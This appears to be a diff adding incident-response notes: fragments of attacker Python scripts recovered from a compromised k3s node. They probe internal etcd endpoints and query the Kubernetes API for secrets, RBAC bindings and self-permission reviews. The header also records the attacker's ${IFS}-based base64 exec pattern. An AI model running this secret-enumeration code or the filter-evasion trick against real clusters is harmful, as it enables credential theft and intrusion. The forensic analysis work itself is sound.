@@ -1,0 +1,33 @@
+# Attacker kubelet-exec payloads (k8s02 k3s-agent memory pid 882).
+# Exec pattern: `/bin/sh -c echo${IFS}<b64> >> /tmp/<file>` -> reconstructs attacker scripts.
+
+===== /tmp/ec.b64 (1 fragments, 350 b64 chars) =====
+return e.code, e.read(300).decode('utf-8','replace')
+    except Exception as e:
+        return 'ERR', str(e)[:80]
+for h in ['10.10.3.10','10.10.3.11']:
+    for scheme in ['http','https']:
+        for p in ['/version','/health','/v2/keys/?recursive=false','/m
+
+===== /tmp/kapi.b64 (3 fragments, 1050 b64 chars) =====
+ception as e:
+        return 'ERR', str(e)
+checks=[
+ ('/version',),
+ ('/api/v1/namespaces/kyc/secrets',),
+ ('/api/v1/namespaces/payments/secrets',),
+ ('/api/v1/namespaces/kube-system/secrets',),
+ ('/api/v1/secrets',),
+ ('/api/v1/nodes',),
+ ('/apis/rbac.authorization.k8s.io/v1/clusterrolebindings',),
+]
+for c in checks:
+    s,b=req(c[0])
+    print('##', c[0], s)
+    print(b[:1200])
+print('## SSRR kube-system')
+s,b=req('/apis/authorization.k8s.io/v1/selfsubjectrulesreviews','POST',{'apiVersion':'authorization.k8s.io/v1','kind':'SelfSubjectRulesReview','spec':{'namespace':'kube-system'}})
+print(s); print(b[:3000])
+print('## SSRR all')
+s,b=req('/apis/authorization.k8s.io/v1/selfsubjectrulesreviews','POST',{'apiVersion':'authorization.k8s.io/v1','kind':'SelfSubjectRulesReview','
+
